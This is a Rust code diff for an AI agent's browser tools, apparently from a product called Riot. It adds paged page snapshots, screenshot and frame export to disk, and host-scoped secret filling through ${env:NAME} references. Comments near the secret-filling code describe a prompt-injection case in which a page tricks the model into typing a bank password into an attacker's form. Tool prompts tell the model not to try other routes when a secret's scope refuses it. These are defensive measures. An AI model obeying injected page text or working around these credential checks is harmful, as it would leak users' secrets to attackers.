@@ -34,7 +34,8 @@ use std::sync::Arc;
 
 use riot_permissions::{MatchMode, RuleSet};
 use riot_protocol::browser::{
-    Action, BrowserUnavailable, CookieOp, InteractError, InterceptOp, Nav, NetQuery, Target, WaitCondition,
+    Action, BrowserUnavailable, CookieOp, InteractError, InterceptOp, Nav, NetQuery, SNAPSHOT_NAME_CHARS,
+    SNAPSHOT_PAGE_LINES, Target, WaitCondition,
 };
 use riot_protocol::message::ToolResultContent;
 use riot_protocol::permission::{
@@ -65,12 +66,14 @@ use super::web::url as weburl;
 /// 但**能力的存在感必须常驻**。少了这一行，模型不知道有浏览器，会去
 /// shell 里 `screencapture` 截整个屏幕、用 osascript 找窗口，然后拿着
 /// 一张截错的图言之凿凿 —— 真实发生过一次，排查方向整个跑偏。
-pub const DEFER_SUMMARY: &str = "drive the built-in browser. Open a page, read its \
-     accessibility tree, click / type / fill forms, take screenshots, read the console \
+pub const DEFER_SUMMARY: &str = "drive the built-in browser. Open a page (including local \
+     `file://` HTML/SVG files), read its accessibility tree, click / type / fill forms, take \
+     screenshots (or save PNGs / animation frame sequences directly to disk), read the console \
      and network traffic, map an element back to its source file, and run web-security \
      probes. Load these whenever the task involves a live page, a running dev server, \
-     or reproducing something visually — this is the only way to see a rendered page, \
-     and a screen-capture command in the shell is NEVER a substitute. Start with \
+     visual checks, or rendering HTML/SVG to images or frames — never launch system \
+     Chrome (`Google Chrome.app --headless`) or shell screen-capture commands as a substitute. \
+     Start with \
      BrowserNavigate and BrowserSnapshot.";
 
 /// 导航的入参。
@@ -93,6 +96,23 @@ struct NavigateInput {
 /// 不需要参数的工具共用。
 #[derive(Debug, serde::Deserialize, schemars::JsonSchema)]
 struct NoInput {}
+
+/// 快照类工具的分页入参。
+#[derive(Debug, serde::Deserialize, schemars::JsonSchema)]
+#[allow(dead_code)]
+struct PageInput {
+    /// 长页面看第几页，从 1 起。不给是第 1 页。
+    #[serde(default)]
+    page: Option<u32>,
+}
+
+/// 读 `page`。0 和缺省一样当第 1 页（宿主那边也这么处理）。
+fn page_arg(input: &serde_json::Value) -> Option<u32> {
+    input
+        .get("page")
+        .and_then(serde_json::Value::as_u64)
+        .and_then(|v| u32::try_from(v).ok())
+}
 
 /// 截图的上限，按 base64 后的长度算。
 ///
@@ -258,12 +278,18 @@ impl Tool for BrowserSnapshot {
              overlap are {BROWSER_SCREENSHOT}. Ambiguity between several identical \
              labels is {BROWSER_VIEW}.\n\
              - It covers the whole page, not just the visible part, so there is no need \
-             to {BROWSER_SCROLL} first."
+             to {BROWSER_SCROLL} first. A long page comes in pages of {SNAPSHOT_PAGE_LINES} \
+             lines: the last line says how many pages there are, and `page` fetches the \
+             next one. Refs are numbered across the whole page, so a ref seen on page 3 \
+             can be clicked directly.\n\
+             - Names longer than {SNAPSHOT_NAME_CHARS} characters are cut and marked as \
+             such. When the full text matters (a long heading, an error banner), read that \
+             element's `innerText` with {BROWSER_EVALUATE}."
         )
     }
 
     fn input_schema(&self) -> schemars::Schema {
-        schemars::schema_for!(NoInput)
+        schemars::schema_for!(PageInput)
     }
 
     fn describe(&self, _input: &serde_json::Value) -> UiText {
@@ -282,8 +308,8 @@ impl Tool for BrowserSnapshot {
         read_current_page()
     }
 
-    async fn call(&self, _input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
-        match ctx.browser.snapshot().await {
+    async fn call(&self, input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
+        match ctx.browser.snapshot(page_arg(&input)).await {
             Ok(s) if s.trim().is_empty() => {
                 ToolOutcome::ok_text("页面上没有可识别的结构。可能还没导航，或者页面是空的。")
             }
@@ -295,6 +321,31 @@ impl Tool for BrowserSnapshot {
 
 // ── 截图 ──────────────────────────────────────────────
 
+/// 批量截帧的帧数上限：3600 帧（30fps 两分钟）。真正防"把硬盘写满"的是
+/// [`MAX_CAPTURE_BYTES`]；这里只挡离谱的数，并且和 `frame_%04d` 的四位编号对得上。
+///
+/// 早先是 240（24fps 约 10 秒），连一段 15 秒的作品集视频都录不完 —— 模型只能
+/// 转去拉起系统 Chrome 用 puppeteer 渲染。卡住会话的担心另有兜底：每一帧都看
+/// 取消令牌，用户随时停得下来。
+const MAX_CAPTURE_FRAMES: u32 = 3600;
+
+/// 一次截帧最多写多少字节。1080p 的无损 PNG 一帧几百 KB 到几 MB，帧数挡不住
+/// 单帧很大的情况；按累计大小停，停下时说清已经存了几帧、在哪儿。
+const MAX_CAPTURE_BYTES: u64 = 2 * 1024 * 1024 * 1024;
+
+/// 批量截帧的配置。
+#[derive(Debug, serde::Deserialize, schemars::JsonSchema)]
+struct FramesInput {
+    /// 要截取的帧数（1 到 3600，30fps 下两分钟）。输出命名为 `frame_0000.png`、`frame_0001.png` ...
+    count: u32,
+    /// 每帧截图前在页面里执行的 JS（函数体，可用参数 `i` 表示帧号 `0..count`、`count`
+    /// 表示总帧数，支持 `await`）。例如：
+    /// `const s = document.querySelector('svg'); s.pauseAnimations(); s.setCurrentTime(i * 0.05);`
+    /// 执行完会自动等两帧渲染提交后再截图。
+    #[serde(default)]
+    step_js: Option<String>,
+}
+
 /// 截图的入参。
 #[derive(Debug, serde::Deserialize, schemars::JsonSchema)]
 #[allow(dead_code)]
@@ -303,6 +354,19 @@ struct ScreenshotInput {
     /// 做视觉回归、验收前后对照时开;想看动画此刻的样子就别开。默认 false。
     #[serde(default)]
     deterministic: bool,
+    /// 是否截整页（最高 8000px）。默认 false 只截当前视口 —— 文字清晰、不闪，
+    /// 要看下方内容滚下去再截；确实需要整页验收时再传 true。
+    #[serde(default)]
+    full_page: bool,
+    /// 直接保存到磁盘，不把图片塞进上下文（只返回路径和体积）。
+    /// 单张模式为文件路径（`.png` 存无损 PNG，其它存 JPEG）；配合 `frames` 时为
+    /// 输出目录（省略则存到会话工件目录）。
+    #[serde(default)]
+    save_to: Option<String>,
+    /// 批量截帧：一次调用循环执行 `step_js` 并把每帧无损 PNG 落盘，供 ffmpeg 合成
+    /// GIF / 视频。不污染上下文、也不用拉起系统 Chrome。
+    #[serde(default)]
+    frames: Option<FramesInput>,
 }
 
 pub struct BrowserScreenshot;
@@ -315,15 +379,26 @@ impl Tool for BrowserScreenshot {
 
     fn prompt(&self, _ctx: &PromptContext) -> String {
         format!(
-            "Takes a full-page screenshot of the current page.\n\
+            "Takes a screenshot of the current browser viewport (default) or the full page \
+             (`full_page: true`), or saves lossless PNGs / animation frame sequences straight \
+             to disk.\n\
              \n\
              - Use it for visual judgement: layout, spacing, colour, overlap, anything \
              that is wrong to the eye but fine in the markup.\n\
+             - Keep `full_page: false` (default) for crisp text and fast capture; scroll and \
+             shoot again to inspect lower sections. Only set `full_page: true` when you truly \
+             need an overview of the entire page in one image (very tall pages are downscaled).\n\
              - Set `deterministic: true` when comparing before and after (visual \
              regression, sign-off). It freezes animations and hides the caret so two \
              shots diff cleanly.\n\
-             - The image is shown to the user in the tool result card. Do NOT try to \
-             embed it in your reply, and do NOT tell the user you cannot show images.\n\
+             - To render HTML/SVG to a PNG file without putting the image into context, pass \
+             `save_to` (e.g. `out.png`). To export an animation as a PNG frame sequence for \
+             GIF/video (e.g. with ffmpeg), pass `frames: {{ count, step_js }}` (and optional \
+             `save_to` directory) — one call captures all frames cleanly without launching \
+             system Chrome (`Google Chrome.app --headless`).\n\
+             - Without `save_to`/`frames`, the image is shown to the user in the tool result \
+             card. Do NOT try to embed it in your reply, and do NOT tell the user you cannot \
+             show images.\n\
              - To find out *what* is on the page, use {BROWSER_SNAPSHOT} instead — it is \
              far cheaper and gives you the refs you need to interact.\n\
              - To tell several identical-looking elements apart before clicking, use \
@@ -349,8 +424,13 @@ impl Tool for BrowserScreenshot {
         }
     }
 
-    fn is_read_only(&self, _input: &serde_json::Value) -> bool {
-        true
+    fn is_read_only(&self, input: &serde_json::Value) -> bool {
+        let writes = input
+            .get("save_to")
+            .and_then(serde_json::Value::as_str)
+            .is_some_and(|s| !s.trim().is_empty())
+            || input.get("frames").is_some_and(|v| !v.is_null());
+        !writes
     }
 
     fn result_budget(&self) -> ResultBudget {
@@ -359,20 +439,84 @@ impl Tool for BrowserScreenshot {
         ResultBudget::Unlimited
     }
 
+    /// 落盘的目标（`save_to`）走路径安全检查：不给的话 `.ssh/`、`.zshrc`、
+    /// `.git/hooks/` 在「自动」档下照写不误。批量截帧时这是输出目录。
+    fn target_path(&self, input: &serde_json::Value) -> Option<PathBuf> {
+        input
+            .get("save_to")
+            .and_then(serde_json::Value::as_str)
+            .map(str::trim)
+            .filter(|s| !s.is_empty())
+            .map(PathBuf::from)
+    }
+
     fn check_permissions(
         &self,
-        _input: &serde_json::Value,
-        _ctx: &PermissionContext,
+        input: &serde_json::Value,
+        ctx: &PermissionContext,
     ) -> PermissionResult {
+        // `frames.step_js` 是在页面里跑任意 JS，和 BrowserEvaluate 同一件事 ——
+        // 按 BrowserEvaluate 的规则和确认办，不能借截图的名义绕过去。
+        let step_js = input
+            .get("frames")
+            .and_then(|f| f.get("step_js"))
+            .and_then(serde_json::Value::as_str)
+            .is_some_and(|js| !js.trim().is_empty());
+        if ctx.is_planning() && !self.is_read_only(input) {
+            return planning_screenshot_verdict(self.target_path(input), step_js, ctx);
+        }
+        if step_js {
+            return evaluate_rules_verdict(ctx);
+        }
+        if !self.is_read_only(input) {
+            return PermissionResult::Passthrough;
+        }
         read_current_page()
     }
 
+    async fn validate_input(
+        &self,
+        input: &serde_json::Value,
+        _ctx: &ToolContext,
+    ) -> Result<(), ValidationError> {
+        let parsed: ScreenshotInput = serde_json::from_value(input.clone())
+            .map_err(|e| ValidationError::rejected(format!("截图参数不对：{e}")))?;
+        if let Some(frames) = &parsed.frames {
+            if frames.count == 0 || frames.count > MAX_CAPTURE_FRAMES {
+                return Err(ValidationError::rejected(format!(
+                    "frames.count 须在 1 到 {MAX_CAPTURE_FRAMES} 之间，现在是 {}。",
+                    frames.count
+                )));
+            }
+            if parsed.full_page {
+                return Err(ValidationError::rejected(
+                    "批量截帧（frames）只支持当前视口，不能和 full_page: true 同用。",
+                ));
+            }
+        }
+        Ok(())
+    }
+
     async fn call(&self, input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
-        let deterministic = input
-            .get("deterministic")
-            .and_then(serde_json::Value::as_bool)
-            == Some(true);
-        let full = match ctx.browser.screenshot(deterministic).await {
+        let parsed: ScreenshotInput = match serde_json::from_value(input) {
+            Ok(p) => p,
+            Err(e) => return ToolOutcome::failed(format!("截图参数不对：{e}")),
+        };
+
+        if let Some(frames) = parsed.frames {
+            return capture_frames_to_disk(frames, parsed.save_to.as_deref(), ctx).await;
+        }
+
+        if let Some(save_to) = parsed.save_to.as_deref().map(str::trim).filter(|s| !s.is_empty()) {
+            return save_single_screenshot(save_to, parsed.deterministic, parsed.full_page, ctx)
+                .await;
+        }
+
+        let full = match ctx
+            .browser
+            .screenshot(parsed.deterministic, parsed.full_page, false)
+            .await
+        {
             Ok(d) => d,
             Err(e) => return ToolOutcome::failed(unavailable_hint(&e)),
         };
@@ -455,6 +599,135 @@ impl Tool for BrowserScreenshot {
             )),
         }
     }
+}
+
+/// 把相对路径按工作区解析；绝对路径原样保留。
+fn resolve_save_path(cwd: &std::path::Path, raw: &str) -> std::path::PathBuf {
+    let p = std::path::Path::new(raw);
+    if p.is_absolute() {
+        p.to_path_buf()
+    } else {
+        cwd.join(p)
+    }
+}
+
+/// 单张截图直接落盘，不把图像塞进模型上下文。
+async fn save_single_screenshot(
+    save_to: &str,
+    deterministic: bool,
+    full_page: bool,
+    ctx: ToolContext,
+) -> ToolOutcome {
+    let dest = resolve_save_path(&ctx.cwd, save_to);
+    let png = dest
+        .extension()
+        .is_some_and(|e| e.eq_ignore_ascii_case("png"));
+    let b64 = match ctx.browser.screenshot(deterministic, full_page, png).await {
+        Ok(d) => d,
+        Err(e) => return ToolOutcome::failed(unavailable_hint(&e)),
+    };
+    let bytes = match base64::Engine::decode(&base64::engine::general_purpose::STANDARD, &b64) {
+        Ok(b) => b,
+        Err(e) => return ToolOutcome::failed(format!("截图解码失败：{e}")),
+    };
+    if let Err(e) = ctx.fs.write(&dest, &bytes).await {
+        return ToolOutcome::failed(format!("写入截图 {} 失败：{e}", dest.display()));
+    }
+    let kb = bytes.len().div_ceil(1024);
+    let fmt = if png { "PNG" } else { "JPEG" };
+    ToolOutcome::ok_text(format!("已保存 {fmt} 截图到 {}（{kb} KB）。", dest.display()))
+}
+
+/// 一次工具调用里循环执行 `step_js` + 截无损 PNG 落盘，供 ffmpeg 合成 GIF / 视频。
+async fn capture_frames_to_disk(
+    frames: FramesInput,
+    save_to: Option<&str>,
+    ctx: ToolContext,
+) -> ToolOutcome {
+    capture_frames_within(frames, save_to, ctx, MAX_CAPTURE_BYTES).await
+}
+
+/// [`capture_frames_to_disk`] 的本体，字节上限可以换（测试用小的）。
+async fn capture_frames_within(
+    frames: FramesInput,
+    save_to: Option<&str>,
+    ctx: ToolContext,
+    byte_budget: u64,
+) -> ToolOutcome {
+    let dir = match save_to.map(str::trim).filter(|s| !s.is_empty()) {
+        Some(p) => resolve_save_path(&ctx.cwd, p),
+        None => ctx
+            .artifacts_dir
+            .join(format!("frames-{}", ctx.tool_use_id.as_str())),
+    };
+    let step_js = frames
+        .step_js
+        .as_deref()
+        .map(str::trim)
+        .filter(|s| !s.is_empty());
+
+    let mut written: u32 = 0;
+    let mut total_bytes: u64 = 0;
+    for i in 0..frames.count {
+        if ctx.cancel.is_cancelled() {
+            return ToolOutcome::ok_text(format!(
+                "已取消：已导出 {written}/{} 帧到 {}。",
+                frames.count,
+                dir.display()
+            ));
+        }
+        if let Some(js) = step_js {
+            let expr = format!(
+                "(async (i, count) => {{\n{js}\nawait new Promise(r => requestAnimationFrame(() => requestAnimationFrame(r)));\n}})({i}, {})",
+                frames.count
+            );
+            if let Err(e) = ctx.browser.evaluate(&expr).await {
+                return ToolOutcome::failed(format!(
+                    "第 {i} 帧执行 step_js 失败（已保存 {written} 帧到 {}）：{e}",
+                    dir.display(),
+                ));
+            }
+        }
+        let b64 = match ctx.browser.screenshot(false, false, true).await {
+            Ok(d) => d,
+            Err(e) => {
+                return ToolOutcome::failed(format!(
+                    "第 {i} 帧截图失败（已保存 {written} 帧到 {}）：{}",
+                    dir.display(),
+                    unavailable_hint(&e)
+                ));
+            }
+        };
+        let bytes = match base64::Engine::decode(&base64::engine::general_purpose::STANDARD, &b64) {
+            Ok(b) => b,
+            Err(e) => return ToolOutcome::failed(format!("第 {i} 帧解码失败：{e}")),
+        };
+        if total_bytes + bytes.len() as u64 > byte_budget {
+            return ToolOutcome::failed(format!(
+                "已写入 {} MB，再写就超过单次截帧的上限（{} MB），停在第 {i} 帧：已保存 \
+                 {written}/{} 帧到 {}。要继续，缩小视口或减少帧数，或者分段导出（step_js \
+                 里按 i 加偏移）。",
+                total_bytes / (1024 * 1024),
+                byte_budget / (1024 * 1024),
+                frames.count,
+                dir.display(),
+            ));
+        }
+        let frame_path = dir.join(format!("frame_{i:04}.png"));
+        if let Err(e) = ctx.fs.write(&frame_path, &bytes).await {
+            return ToolOutcome::failed(format!("写入 {} 失败：{e}", frame_path.display()));
+        }
+        written += 1;
+        total_bytes += bytes.len() as u64;
+    }
+
+    let last = written.saturating_sub(1);
+    ToolOutcome::ok_text(format!(
+        "已导出 {written} 帧无损 PNG 到 {}（frame_0000.png ~ frame_{last:04}.png）。\
+         可直接用 ffmpeg（如 `-i {}/frame_%04d.png`）合成 GIF 或视频。",
+        dir.display(),
+        dir.display()
+    ))
 }
 
 // ── 带编号框的视口快照（Set-of-Marks）────────────────────
@@ -639,7 +912,7 @@ async fn finish_interaction(
 
     match observe_mode(input) {
         Observe::None => ToolOutcome::ok_text(msg),
-        Observe::Snapshot => match ctx.browser.snapshot().await {
+        Observe::Snapshot => match ctx.browser.snapshot(None).await {
             Ok(s) if s.trim().is_empty() => ToolOutcome::ok_text(msg),
             Ok(s) => ToolOutcome::ok_text(format!("{msg}\n\n当前页面结构：\n{s}")),
             Err(e) => ToolOutcome::ok_text(format!("{msg}\n（顺带回看页面结构失败：{e}）")),
@@ -682,6 +955,10 @@ impl Tool for BrowserConsole {
              - It reports what the page said about itself. Failed requests, status \
              codes and response bodies are {BROWSER_NETWORK}; slow rendering is \
              {BROWSER_PERF}.\n\
+             - Each call returns the messages logged since the previous call and then \
+             clears them, so call it right after the action you want to check. When \
+             there are too many, the newest are kept and the first line says how many \
+             older ones were dropped.\n\
              - Do NOT use {BROWSER_EVALUATE} to scrape `console` by hand — messages \
              from before your script ran are already gone by then."
         )
@@ -709,7 +986,9 @@ impl Tool for BrowserConsole {
 
     async fn call(&self, _input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
         match ctx.browser.console().await {
-            Ok(logs) if logs.is_empty() => ToolOutcome::ok_text("console 是空的，没有报错。"),
+            Ok(logs) if logs.is_empty() => {
+                ToolOutcome::ok_text("上次读取之后 console 没有新消息，没有报错。")
+            }
             Ok(logs) => ToolOutcome::ok_text(logs.join("\n")),
             Err(e) => ToolOutcome::failed(unavailable_hint(&e)),
         }
@@ -996,6 +1275,9 @@ impl Tool for BrowserSourceOf {
 struct ReadTabInput {
     /// 要读的标签页号，来自 BrowserTabs 的 list。
     tab: u32,
+    /// 长页面看第几页，从 1 起。不给是第 1 页。
+    #[serde(default)]
+    page: Option<u32>,
 }
 
 pub struct BrowserReadTab;
@@ -1018,7 +1300,9 @@ impl Tool for BrowserReadTab {
              only ever apply to the active tab, which is the contract that keeps you and \
              the user looking at the same thing.\n\
              - For the tab that is already active, use {BROWSER_SNAPSHOT} — it gives you \
-             refs and this one does not."
+             refs and this one does not.\n\
+             - A long page comes in pages; the last line says how many, and `page` fetches \
+             the next one."
         )
     }
 
@@ -1064,7 +1348,7 @@ impl Tool for BrowserReadTab {
         else {
             return ToolOutcome::failed("缺少标签页号 tab。");
         };
-        match ctx.browser.snapshot_tab(tab).await {
+        match ctx.browser.snapshot_tab(tab, page_arg(&input)).await {
             Ok(s) if s.trim().is_empty() => {
                 ToolOutcome::ok_text(format!("标签页 [{tab}] 上没有可识别的结构。"))
             }
@@ -1389,7 +1673,7 @@ impl Tool for BrowserType {
     async fn validate_input(
         &self,
         input: &serde_json::Value,
-        _ctx: &ToolContext,
+        ctx: &ToolContext,
     ) -> Result<(), ValidationError> {
         if type_target(input).is_none() {
             return Err(ValidationError::rejected(
@@ -1399,7 +1683,8 @@ impl Tool for BrowserType {
         if input.get("text").and_then(|v| v.as_str()).is_none() {
             return Err(ValidationError::rejected("缺少要输入的 text。"));
         }
-        check_env_ref_names(input)
+        check_env_ref_names(input)?;
+        precheck_page(ctx, &input_env_refs(input)).await
     }
 
     fn check_permissions(
@@ -1415,25 +1700,24 @@ impl Tool for BrowserType {
             return ToolOutcome::failed("要填哪个输入框:给 ref、selector 或 target_text 之一。");
         };
         let mut used = Vec::new();
-        let text = match resolve_env_refs(
-            input
-                .get("text")
-                .and_then(|v| v.as_str())
-                .unwrap_or_default(),
-            &mut used,
-        ) {
+        let raw = input
+            .get("text")
+            .and_then(|v| v.as_str())
+            .unwrap_or_default();
+        let text = match crate::secrets::expand(&ctx, raw, None, &mut used).await {
             Ok(t) => t,
-            Err(name) => return ToolOutcome::failed(missing_env_hint(&name)),
+            Err(hint) => return ToolOutcome::failed(hint),
         };
         let submit = input
             .get("submit")
             .and_then(|v| v.as_bool())
             .unwrap_or(false);
-        let outcome = match ctx.browser.type_text(t, &text, submit).await {
+        let scopes = crate::secrets::scopes_for_host(&used);
+        let outcome = match type_value(&ctx, t, &text, submit, scopes).await {
             Ok(msg) => finish_interaction(&ctx, &input, msg).await,
             Err(e) => ToolOutcome::failed(interact_hint(e)),
         };
-        scrub_outcome(outcome, &used)
+        crate::secrets::scrub_outcome(outcome, &used)
     }
 }
 
@@ -1467,37 +1751,22 @@ fn type_target(input: &serde_json::Value) -> Option<Target> {
 // ── 填入环境变量 ──────────────────────────────────────
 //
 // 自动登录要把密码填进页面，但密码不能经过模型：模型在 BrowserType 的 `text`、
-// BrowserFillForm 的 `value` 里写 `${env:NAME}`，工具在交给宿主前换成「设置 →
-// 环境变量」里的值（和 MCP 配置里的 `${env:NAME}` 同一个写法）。模型的输入、
+// BrowserFillForm 的 `value` 里写 `${env:NAME}`，工具在交给宿主前换成保险箱里的
+// 值（先会话层、再「设置 → 环境变量」，见 `user_env::lookup`）。写法和解析规则
+// 与 MCP 配置里的 `${env:NAME}` 是同一份（`riot_protocol::secret`）。模型的输入、
 // transcript、工具卡片里都只有名字。
-//
-// 只认 `${env:…}`、不认 `$NAME`：页面上真要输入一段 `$FOO` 文本的时候，不该
-// 被当成变量引用拦下来。
-
-const ENV_REF_OPEN: &str = "${env:";
 
 /// BrowserType / BrowserFillForm 的说明里共用的一段。
-const ENV_FILL_PROMPT: &str = "- Passwords, account names and other secrets the user saved in \
-     Settings → Environment Variables: write `${env:NAME}` in place of the value (the whole \
-     value, or part of it like `${env:CORP_USER}@corp.com`). Riot fills in the real value; you \
-     never see it, and the user is asked to confirm each time. If the variable is missing, \
-     call RequestEnv first. NEVER ask the user to paste a password into the conversation.";
-
-/// 文本里引用的变量名，按出现顺序，不去重。没闭合的 `${env:` 原样当文本。
-fn env_ref_names(text: &str) -> Vec<&str> {
-    let mut names = Vec::new();
-    let mut rest = text;
-    while let Some(start) = rest.find(ENV_REF_OPEN) {
-        let after = &rest[start + ENV_REF_OPEN.len()..];
-        let Some(end) = after.find('}') else { break };
-        names.push(after[..end].trim());
-        rest = &after[end + 1..];
-    }
-    names
-}
+const ENV_FILL_PROMPT: &str = "- Passwords, account names, tokens and other secrets — the ones \
+     the user saved in Settings → Environment Variables, and the ones you stored earlier in this \
+     session with `save_as`: write `${env:NAME}` in place of the value (the whole value, or part \
+     of it like `${env:CORP_USER}@corp.com`). Riot fills in the real value; you never see it, and \
+     the user is asked to confirm. A stored value may only go to the sites its scope allows; \
+     outside that it is refused — do not try another way. If the variable is missing, call \
+     RequestEnv first. NEVER ask the user to paste a password into the conversation.";
 
 /// 一次调用里所有要填的文本（BrowserType 的 `text`、BrowserFillForm 每个字段的
-/// `value`）引用到的变量名，去重。
+/// `value`）引用到的变量名，去重。合不合法都算（校验要用）。
 fn input_env_refs(input: &serde_json::Value) -> Vec<String> {
     let texts = input
         .get("text")
@@ -1513,7 +1782,7 @@ fn input_env_refs(input: &serde_json::Value) -> Vec<String> {
         );
     let mut names: Vec<String> = Vec::new();
     for t in texts {
-        for n in env_ref_names(t) {
+        for n in riot_protocol::secret::env_ref_names_raw(t) {
             if !names.iter().any(|x| x == n) {
                 names.push(n.to_owned());
             }
@@ -1522,40 +1791,10 @@ fn input_env_refs(input: &serde_json::Value) -> Vec<String> {
     names
 }
 
-/// 把 `${env:NAME}` 换成真实值；用到的 (名字, 值) 记进 `used`，留给结果清洗。
-/// 有变量没配置时返回它的名字。
-fn resolve_env_refs(text: &str, used: &mut Vec<(String, String)>) -> Result<String, String> {
-    if !text.contains(ENV_REF_OPEN) {
-        return Ok(text.to_owned());
-    }
-    let vars = crate::user_env::snapshot();
-    let mut out = String::with_capacity(text.len());
-    let mut rest = text;
-    while let Some(start) = rest.find(ENV_REF_OPEN) {
-        let after = &rest[start + ENV_REF_OPEN.len()..];
-        let Some(end) = after.find('}') else { break };
-        let name = after[..end].trim();
-        let Some((_, value)) = vars.iter().find(|(k, _)| k == name) else {
-            return Err(name.to_owned());
-        };
-        out.push_str(&rest[..start]);
-        out.push_str(value);
-        if !used.iter().any(|(k, _)| k == name) {
-            used.push((name.to_owned(), value.clone()));
-        }
-        rest = &after[end + 1..];
-    }
-    out.push_str(rest);
-    Ok(out)
-}
-
-/// `${env:…}` 里得是 shell 能引用的那种名字（和 RequestEnv、设置页同一条规则）。
-fn check_env_ref_names(input: &serde_json::Value) -> Result<(), ValidationError> {
-    for name in input_env_refs(input) {
-        let mut chars = name.chars();
-        let valid = matches!(chars.next(), Some(c) if c.is_ascii_alphabetic() || c == '_')
-            && chars.all(|c| c.is_ascii_alphanumeric() || c == '_');
-        if !valid {
+/// 一段文本里 `${env:…}` 的名字要合法。
+fn check_ref_names(text: &str) -> Result<(), ValidationError> {
+    for name in riot_protocol::secret::env_ref_names_raw(text) {
+        if !riot_protocol::secret::valid_env_name(name) {
             return Err(ValidationError::rejected(format!(
                 "`${{env:{name}}}` 里的变量名不合法：只能用字母、数字、下划线，且不能以数字开头。"
             )));
@@ -1564,79 +1803,74 @@ fn check_env_ref_names(input: &serde_json::Value) -> Result<(), ValidationError>
     Ok(())
 }
 
-fn missing_env_hint(name: &str) -> String {
-    format!(
-        "环境变量 {name} 还没有配置，什么都没填。先用 RequestEnv 请用户填写，再用 \
-         `${{env:{name}}}` 重试；不要让用户把值发在对话里。"
-    )
-}
-
-/// 宿主的回执会把填进去的文本原样报回来（"已在 … 输入 \"…\""）。结果出口
-/// 虽然还有一道按值遮蔽，但它放过 6 个字符以下的值 —— 短密码一样是密码，
-/// 这里不论长短都换回引用写法。
-fn scrub_env_values(text: &str, used: &[(String, String)]) -> String {
-    let mut sorted: Vec<&(String, String)> = used.iter().collect();
-    sorted.sort_by_key(|(_, v)| std::cmp::Reverse(v.len()));
-    let mut out = text.to_owned();
-    for (name, value) in sorted {
-        if !value.is_empty() {
-            out = out.replace(value.as_str(), &format!("${{env:{name}}}"));
+/// `${env:…}` 里得是 shell 能引用的那种名字（和 RequestEnv、设置页同一条规则）。
+fn check_env_ref_names(input: &serde_json::Value) -> Result<(), ValidationError> {
+    for name in input_env_refs(input) {
+        if !riot_protocol::secret::valid_env_name(&name) {
+            return Err(ValidationError::rejected(format!(
+                "`${{env:{name}}}` 里的变量名不合法：只能用字母、数字、下划线，且不能以数字开头。"
+            )));
         }
     }
-    out
+    Ok(())
 }
 
-fn scrub_outcome(outcome: ToolOutcome, used: &[(String, String)]) -> ToolOutcome {
-    if used.is_empty() {
-        return outcome;
+/// 要送到当前页面的值，先按当前页面的 host 预检范围 —— 越界的在问用户之前就
+/// 拒掉，而不是让用户点完允许再失败。这只是预检：宿主执行时按目标元素所在
+/// frame 的 host 再核一遍，那才是边界。
+async fn precheck_page(ctx: &ToolContext, names: &[String]) -> Result<(), ValidationError> {
+    if names.is_empty() {
+        return Ok(());
     }
-    match outcome {
-        ToolOutcome::Ok {
-            model_content: ToolResultContent::Text { text },
-            ui_payload,
-            side_messages,
-        } => ToolOutcome::Ok {
-            model_content: ToolResultContent::Text {
-                text: scrub_env_values(&text, used),
-            },
-            ui_payload,
-            side_messages,
-        },
-        ToolOutcome::Failed {
-            error_for_model,
-            ui_payload,
-        } => ToolOutcome::Failed {
-            error_for_model: scrub_env_values(&error_for_model, used),
-            ui_payload,
-        },
-        other => other,
+    let host = riot_protocol::secret::url_host(&ctx.browser.current_url().await).unwrap_or_default();
+    let dest = riot_protocol::secret::Destination::Web(host);
+    for name in names {
+        if let crate::user_env::Lookup::Found { scope, .. } =
+            crate::user_env::lookup(ctx.session_id.as_str(), name)
+            && !riot_protocol::secret::scope_allows(&scope, &dest)
+        {
+            return Err(ValidationError::rejected(crate::secrets::out_of_scope_hint(
+                name, &scope, &dest,
+            )));
+        }
+    }
+    Ok(())
+}
+
+/// 往页面里输入一段可能带机密值的文本：用到了范围受限的值时走宿主复核的路径。
+async fn type_value(
+    ctx: &ToolContext,
+    target: Target,
+    text: &str,
+    submit: bool,
+    scopes: Vec<Vec<String>>,
+) -> Result<String, InteractError> {
+    if scopes.is_empty() {
+        ctx.browser.type_text(target, text, submit).await
+    } else {
+        ctx.browser.type_guarded(target, text, submit, scopes).await
     }
 }
 
-/// 要把已保存的变量填进页面：每次都问，不给"总是允许"。
+/// 要把保险箱里的值填进页面：凭证类确认（见 [`crate::secrets::consent`]）。
 ///
 /// `[约束]` 理由是安全检查而不是 `Consent`。页面内容可能是提示注入，
 /// 能让模型把 `${env:BANK_PASSWORD}` 填进攻击者页面上的一个普通文本框 ——
 /// 「自动」和之前点过的"总是允许操作页面"都不能替用户答应这件事，只有
 /// 「全部放行」（用户明示交出一切，定时任务无人值守就是这一档）才放行。
+/// 范围不限的值（设置层默认）也不给「总是允许」。
 fn env_fill_consent(
     input: &serde_json::Value,
     ctx: &PermissionContext,
 ) -> Option<PermissionResult> {
-    if ctx.is_planning() {
-        return None;
-    }
     let names = input_env_refs(input);
-    if names.is_empty() {
-        return None;
-    }
-    Some(PermissionResult::Ask {
-        message: ui_text!("tools.ask.browser.fillEnv", names = names.join(", ")),
-        suggestions: Vec::new(),
-        reason: DecisionReason::SafetyCheck {
-            safety: SafetyKind::Credentials,
-        },
-    })
+    crate::secrets::consent(
+        &names,
+        "web",
+        ui_text!("tools.ask.secret.web", names = names.join(", ")),
+        ctx,
+        true,
+    )
 }
 
 // ── 填表 ──────────────────────────────────────────────
@@ -1739,7 +1973,7 @@ impl Tool for BrowserFillForm {
     async fn validate_input(
         &self,
         input: &serde_json::Value,
-        _ctx: &ToolContext,
+        ctx: &ToolContext,
     ) -> Result<(), ValidationError> {
         let Some(fields) = input.get("fields").and_then(|v| v.as_array()) else {
             return Err(ValidationError::rejected("缺少 fields。"));
@@ -1761,7 +1995,8 @@ impl Tool for BrowserFillForm {
                 )));
             }
         }
-        check_env_ref_names(input)
+        check_env_ref_names(input)?;
+        precheck_page(ctx, &input_env_refs(input)).await
     }
 
     fn check_permissions(
@@ -1775,7 +2010,7 @@ impl Tool for BrowserFillForm {
     async fn call(&self, input: serde_json::Value, ctx: ToolContext) -> ToolOutcome {
         let mut used = Vec::new();
         let outcome = self.fill(&input, &ctx, &mut used).await;
-        scrub_outcome(outcome, &used)
+        crate::secrets::scrub_outcome(outcome, &used)
     }
 }
 
